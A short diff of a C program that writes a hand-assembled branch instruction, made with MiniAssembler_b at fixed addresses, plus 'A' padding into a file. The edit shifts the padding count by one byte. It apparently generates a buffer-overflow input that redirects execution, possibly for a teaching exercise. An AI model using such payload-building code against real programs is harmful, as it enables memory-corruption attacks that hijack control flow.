@@ -37,7 +37,7 @@ int main() {
     branchCode = MiniAssembler_b(0x40089c, 0x420074);
     fwrite(&branchCode, sizeof(unsigned int), 1, psFile);
 
-    for (buffer = 31; buffer < 48; buffer++) {
+    for (buffer = 32; buffer < 48; buffer++) {
         fputc('A', psFile);
     }
 
